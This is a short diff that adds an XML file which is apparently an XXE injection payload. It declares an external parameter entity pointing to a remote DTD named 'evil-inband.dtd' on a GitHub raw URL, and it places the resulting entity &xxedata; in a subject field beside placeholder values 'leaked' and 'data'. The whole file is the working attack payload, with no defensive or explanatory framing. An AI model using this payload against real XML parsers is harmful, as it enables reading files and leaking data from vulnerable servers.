@@ -1,0 +1,10 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE Attributes [
+  <!ENTITY % dtd SYSTEM "https://raw.githubusercontent.com/Chooter/xxe-dtd/main/evil-inband.dtd">
+  %dtd;
+]>
+<Attributes>
+  <subject>&xxedata;</subject>
+  <firstName>leaked</firstName>
+  <lastName>data</lastName>
+</Attributes>
